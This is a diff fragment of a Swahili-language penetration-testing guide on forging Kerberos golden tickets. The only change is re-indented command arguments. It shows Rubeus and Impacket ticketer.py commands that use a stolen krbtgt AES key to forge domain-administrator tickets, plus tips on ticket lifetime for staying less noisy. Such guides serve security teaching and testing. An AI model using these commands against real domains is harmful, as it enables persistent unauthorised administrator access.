@@ -46,8 +46,8 @@ Rubeus.exe golden /aes256:<krbtgt_aes256> /user:<username> /ldap /printcmd /nowr
 Kutoka Linux, versions za hivi karibuni za Impacket pia zinaunga mkono kuongeza PAC structures mpya na kuweka validity period halisi:
 ```bash
 python3 ticketer.py -aesKey <krbtgt_aes256> -domain-sid <DOMAIN_SID> -domain <DOMAIN> \
--user-id 500 -groups 512,513,518,519 -duration 10 \
--extra-pac administrator
+  -user-id 500 -groups 512,513,518,519 -duration 10 \
+  -extra-pac administrator
 ```
 - `-duration` iko katika **masaa**. Chaguo-msingi ni **miaka 10**, ambayo husababisha kelele nyingi.
 - `-extra-pac` huongeza taarifa mpya za `UPN_DNS` PAC.
